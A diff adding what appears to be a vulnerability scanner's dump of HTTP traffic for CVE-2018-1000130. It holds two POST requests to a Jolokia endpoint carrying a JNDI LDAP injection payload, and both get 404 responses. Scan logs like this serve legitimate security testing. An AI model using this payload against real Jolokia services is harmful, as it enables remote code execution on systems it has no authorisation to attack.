@@ -1,0 +1,54 @@
+[CVE-2018-1000130] Dumped HTTP request for http://gateway:8080/jolokia/read/getDiagnosticOptions
+
+
+POST /jolokia/read/getDiagnosticOptions HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (CentOS; Linux i686; rv:126.0) Gecko/20100101 Firefox/126.0
+Connection: close
+Content-Length: 151
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+{
+   "type":"read",
+   "mbean":"java.lang:type=Memory",
+   "target":{
+      "url":"service:jmx:rmi:///jndi/ldap://127.0.0.1:1389/o=tomcat"
+   }
+}
+[CVE-2018-1000130] Dumped HTTP response http://gateway:8080/jolokia/read/getDiagnosticOptions
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 284
+Content-Type: text/html;charset=UTF-8
+
+<html><body><h1>Whitelabel Error Page</h1><p>This application has no configured error view, so you are seeing this as a fallback.</p><div id='created'>Thu Dec 03 09:41:07 UTC 2026</div><div>[135dd76e-361] There was an unexpected error (type=Not Found, status=404).</div></body></html>
+[CVE-2018-1000130] Dumped HTTP request for http://gateway:8080/jolokia/read/getDiagnosticOptions
+
+
+POST /jolokia/read/getDiagnosticOptions HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Knoppix; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+Connection: close
+Content-Length: 151
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+{
+   "type":"read",
+   "mbean":"java.lang:type=Memory",
+   "target":{
+      "url":"service:jmx:rmi:///jndi/ldap://127.0.0.1:1389/o=tomcat"
+   }
+}
+[CVE-2018-1000130] Dumped HTTP response http://gateway:8080/jolokia/read/getDiagnosticOptions
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 284
+Content-Type: text/html;charset=UTF-8
+
+<html><body><h1>Whitelabel Error Page</h1><p>This application has no configured error view, so you are seeing this as a fallback.</p><div id='created'>Thu Dec 03 09:41:10 UTC 2026</div><div>[ab330d7b-469] There was an unexpected error (type=Not Found, status=404).</div></body></html>
